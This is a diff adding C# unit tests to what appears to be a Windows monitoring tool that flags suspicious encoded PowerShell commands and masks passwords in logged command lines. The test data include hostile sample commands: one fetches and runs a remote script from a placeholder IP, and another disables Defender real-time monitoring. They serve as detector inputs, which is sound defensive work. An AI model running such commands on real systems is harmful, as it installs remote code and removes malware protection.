@@ -102,6 +102,34 @@ namespace PcCheck.Tests
             Assert.Contains("DisableRealtimeMonitoring", _told[1].Detail.Split('\n').Last());
         }
 
+        [Theory]
+        [InlineData("Get-ChildItem 'D:\\Проект' | Select-Object Name", "-NoProfile", false)]
+        [InlineData("Get-ChildItem 'D:\\Проект' | Select-Object Name", "-w hidden", true)]
+        [InlineData("& ([scriptblock]::Create($a + $b))", "-NoProfile", true)]
+        [InlineData("cscript C:\\Users\\Public\\run.vbs", "-NoProfile", true)]
+        [InlineData("iex (iwr http://203.0.113.9/a.ps1)", "-NoProfile", true)]
+        [InlineData("Set-MpPreference -DisableRealtimeMonitoring $true", "-NoProfile", true)]
+        public void Encoded_command_is_told_by_what_is_inside(string inside, string flags, bool told)
+        {
+            _commands[100] = "powershell.exe " + flags + " -EncodedCommand " + Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes(inside));
+            See(Here);
+            See(Here, Started(), @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe");
+            Assert.Equal(told ? 1 : 0, _told.Count);
+            if (told) Assert.Contains(inside.Substring(0, 12), _told[0].Detail);
+            Assert.Equal(told, _recorder.Day.Episodes.Count > 0);
+        }
+
+        [Fact]
+        public void Long_command_without_spaces_is_read_in_time()
+        {
+            string body = new string('x', 3900);
+            var clock = System.Diagnostics.Stopwatch.StartNew();
+            Assert.Contains(body, Secrets.Hide("tool.exe " + body));
+            Assert.True(clock.ElapsedMilliseconds < 1000, "разбор занял, мс: " + clock.ElapsedMilliseconds);
+            Assert.DoesNotContain("Pa55", Secrets.Hide("$x = 'Pa55 word' | ConvertTo-SecureString -AsPlainText"));
+            Assert.DoesNotContain("Pa55", Secrets.Hide("Pa55word | ConvertTo-SecureString -AsPlainText"));
+        }
+
         [Fact]
         public void Program_started_before_midnight_is_still_a_stranger_after_it()
         {
